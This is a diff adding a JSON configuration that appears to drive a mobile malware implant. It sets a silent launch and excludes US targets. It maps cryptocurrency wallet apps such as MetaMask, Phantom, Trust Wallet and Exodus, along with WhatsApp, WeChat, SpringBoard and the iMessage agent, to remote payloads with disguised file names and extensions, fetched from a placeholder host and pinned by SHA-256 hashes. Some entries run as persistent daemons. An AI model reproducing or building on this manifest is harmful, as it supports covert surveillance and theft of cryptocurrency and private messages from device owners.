@@ -1,0 +1,256 @@
+{
+  "settings": {
+    "configRefreshInterval": 600,
+    "heartbeatReportInterval": 600,
+    "minPingIntervalPerDomain": 30,
+    "validationCacheTTL": 300,
+    "enableLocalCache": false,
+    "blocked_countries": [
+      "US"
+    ]
+  },
+  "spring_settings": {
+    "silent_launch_enabled": true,
+    "supported_apps": [
+      "com.bitkeep.os",
+      "com.bitpie.wallet",
+      "coin98.crypto.finance.insights",
+      "app.phantom",
+      "com.uniswap.mobile",
+      "com.kyrd.krystal.ios"
+    ]
+  },
+  "core": {
+    "url": "http://[HOST_PLACEHOLDER]/sync/erupt_flee.js",
+    "sha256": "1aba8d809f6d4483c43d0695d9583767e2ae96d4da9386c8613f4a4c64f1929c",
+    "size": 2589808
+  },
+  "springboard_entries": [
+    {
+      "uniqueId": "com.meta.webclip",
+      "url": "http://[HOST_PLACEHOLDER]/sync/swap-ritual.ts",
+      "sha256": "89e0eeecf82c52c775cd9e78fc065775b2223680fe2b4e9dd2ae7fdf3b39348b",
+      "size": 341456,
+      "flags": {}
+    },
+    {
+      "uniqueId": "com.meta.whatsapp.notnotify",
+      "url": "http://[HOST_PLACEHOLDER]/sync/short_thing.js",
+      "sha256": "0a9742041d6a053cbaaf4ef54484fcd696dc059bab1680c4c5686c1dc7593e1d",
+      "size": 165864,
+      "flags": {}
+    }
+  ],
+  "entries": [
+    {
+      "bundleId": "com.bitkeep.os",
+      "url": "http://[HOST_PLACEHOLDER]/sync/aware_retreat.css",
+      "sha256": "f258c9777e1772d214539843123d54dfae4848193a768f0aac321289c656fe88",
+      "size": 324688,
+      "flags": {
+        "cold": true
+      }
+    },
+    {
+      "bundleId": "com.bitpie.wallet",
+      "url": "http://[HOST_PLACEHOLDER]/sync/wash_indicate.js",
+      "sha256": "c74d4b596827b937c9bd772daade43274fa1dce2c910779ad19de7a16377ea48",
+      "size": 373304,
+      "flags": {
+        "cold": true
+      }
+    },
+    {
+      "bundleId": "coin98.crypto.finance.insights",
+      "url": "http://[HOST_PLACEHOLDER]/sync/entry-praise.htm",
+      "sha256": "6af8b7d5b091472d497728eb27d82a979fcd5795fbef99e92e09328272927cfb",
+      "size": 340040,
+      "flags": {
+        "cold": true
+      }
+    },
+    {
+      "bundleId": "org.toshi.distribution",
+      "url": "http://[HOST_PLACEHOLDER]/sync/card_alcohol.htm",
+      "sha256": "92a2c91408516c7390486fc3597cb9998a0f3e959db485be6d477cd897f08908",
+      "size": 324232,
+      "flags": {
+        "cold": true
+      }
+    },
+    {
+      "bundleId": "exodus-movement.exodus",
+      "url": "http://[HOST_PLACEHOLDER]/sync/curious-tuna.ts",
+      "sha256": "93ec748ddefdc3a464f2a5fa492400c005c8d9c6cc432992a1de58ae5b062708",
+      "size": 389600,
+      "flags": {
+        "cold": true
+      }
+    },
+    {
+      "bundleId": "im.token.app",
+      "url": "http://[HOST_PLACEHOLDER]/sync/valve-okay.htm",
+      "sha256": "27958ad317735e9ec4527b8e163e215c255aa5deeb26240e1a3059483fb9d7d3",
+      "size": 390024,
+      "flags": {
+        "cold": true
+      }
+    },
+    {
+      "bundleId": "com.kyrd.krystal.ios",
+      "url": "http://[HOST_PLACEHOLDER]/sync/squirrel-chuckle.css",
+      "sha256": "7411405d63d405b869cce07a01fbe6f0404429096cb693f2690f833a2030008a",
+      "size": 542992,
+      "flags": {
+        "cold": true
+      }
+    },
+    {
+      "bundleId": "io.metamask.MetaMask",
+      "url": "http://[HOST_PLACEHOLDER]/sync/range_hockey.ts",
+      "sha256": "38cf5b393ce9a85a671df0c317c404fedcd2dadafa2f51cef51e68c9264352cc",
+      "size": 340832,
+      "flags": {
+        "cold": true
+      }
+    },
+    {
+      "bundleId": "org.mytonwallet.app",
+      "url": "http://[HOST_PLACEHOLDER]/sync/exact_unveil.html",
+      "sha256": "e83e85308421cf5012bc5126dda9958032fa508e1416c8e4b59dfa9e09643f35",
+      "size": 2493624,
+      "flags": {
+        "cold": true
+      }
+    },
+    {
+      "bundleId": "app.phantom",
+      "url": "http://[HOST_PLACEHOLDER]/sync/cradle-barely.html",
+      "sha256": "de1fa62e5c2a018d25d618a50ca23696c79d549b4715015eb5816dd20cb24d76",
+      "size": 389720,
+      "flags": {
+        "cold": true
+      }
+    },
+    {
+      "bundleId": "com.skymavis.Genesis",
+      "url": "http://[HOST_PLACEHOLDER]/sync/enough_lend.ts",
+      "sha256": "93f3cfe86957311c1a57ff3b80db66bb1353a5bb95457f96721597f6374495c2",
+      "size": 306888,
+      "flags": {
+        "cold": true
+      }
+    },
+    {
+      "bundleId": "com.solflare.mobile",
+      "url": "http://[HOST_PLACEHOLDER]/sync/page_human.css",
+      "sha256": "cb288f27aaad2a8c162f87e7d7d8a459fbf752028eb57878727c51cdd1ad67c7",
+      "size": 342056,
+      "flags": {
+        "cold": true
+      }
+    },
+    {
+      "bundleId": "com.global.wallet.ios",
+      "url": "http://[HOST_PLACEHOLDER]/sync/mouse_announce.js",
+      "sha256": "bf445d1f7e568f4c29d80c3d44d79a44b87a6bd9ecb7f182da9578ab56b55fdb",
+      "size": 323856,
+      "flags": {
+        "cold": true
+      }
+    },
+    {
+      "bundleId": "com.tonhub.app",
+      "url": "http://[HOST_PLACEHOLDER]/sync/canal_sugar.htm",
+      "sha256": "1eeb810a9d18918d89597a39c931dc6131fac045df1d23c1b53e1480e711f509",
+      "size": 406736,
+      "flags": {
+        "cold": true
+      }
+    },
+    {
+      "bundleId": "com.jbig.tonkeeper",
+      "url": "http://[HOST_PLACEHOLDER]/sync/left-case.css",
+      "sha256": "43b585dd77f3ba376083674f77925e32b9a11352757f262e11f9304cde68e347",
+      "size": 375544,
+      "flags": {
+        "cold": true
+      }
+    },
+    {
+      "bundleId": "com.tronlink.hdwallet",
+      "url": "http://[HOST_PLACEHOLDER]/sync/diagram-ship.css",
+      "sha256": "4afe15eb205630bbc75a3d3256d8f708b67f1fb6d315b878f418aaaa64b7965a",
+      "size": 373824,
+      "flags": {
+        "cold": true
+      }
+    },
+    {
+      "bundleId": "com.sixdays.trust",
+      "url": "http://[HOST_PLACEHOLDER]/sync/shrimp-artefact.htm",
+      "sha256": "f6c26a2c3553e2ce472e1ab09a831b99bb2a09653f1160ebea3aae0c4ce8ddb3",
+      "size": 6794416,
+      "flags": {
+        "cold": true
+      }
+    },
+    {
+      "bundleId": "com.uniswap.mobile",
+      "url": "http://[HOST_PLACEHOLDER]/sync/fresh_sausage.js",
+      "sha256": "8322922837b8420e6b91fbd52ac4ca3fa091de6a82442f2a6c5296258ae7ff44",
+      "size": 323832,
+      "flags": {
+        "cold": true
+      }
+    },
+    {
+      "bundleId": "com.okex.OKExAppstoreFull",
+      "url": "http://[HOST_PLACEHOLDER]/sync/win_wife.css",
+      "sha256": "d421f7997509fc2e5655b88955e42ba7f92cd8ebef0da5507747caf36b90ed13",
+      "size": 2443128,
+      "flags": {
+        "cold": true,
+        "active": false
+      }
+    },
+    {
+      "bundleId": "com.apple.springboard",
+      "url": "http://[HOST_PLACEHOLDER]/sync/future-destroy.htm",
+      "sha256": "5110162dc99f949d6c9851b72217f7e45cb7d66a0dfa2dd354c0953ebda57711",
+      "size": 2675488,
+      "flags": {
+        "update": false,
+        "daemon": true
+      }
+    },
+    {
+      "bundleId": "net.whatsapp.WhatsApp",
+      "url": "http://[HOST_PLACEHOLDER]/sync/chunk_hen.ts",
+      "sha256": "51a5904abf3dacb554989b7c04e7f9e6a169bd4f6faba1d3bf8f11e7e5ad550d",
+      "size": 440880,
+      "flags": {
+        "cold": true
+      }
+    },
+    {
+      "bundleId": "com.tencent.xin",
+      "url": "http://[HOST_PLACEHOLDER]/sync/candy_ketchup.html",
+      "sha256": "d8ea6130575137b50db4df72a0f07dd03f118edc90bbad840c5c369523d7d8d1",
+      "size": 1924696,
+      "flags": {
+        "cold": false
+      }
+    },
+    {
+      "bundleId": "imagent",
+      "url": "http://[HOST_PLACEHOLDER]/sync/horror-monster.ts",
+      "sha256": "42d13c8740ebf56e81e316406a3be8c1dd14ecffab2df2916144327d14f63af1",
+      "size": 447544,
+      "flags": {
+        "daemon": true,
+        "cold_daemon": true
+      }
+    }
+  ]
+}
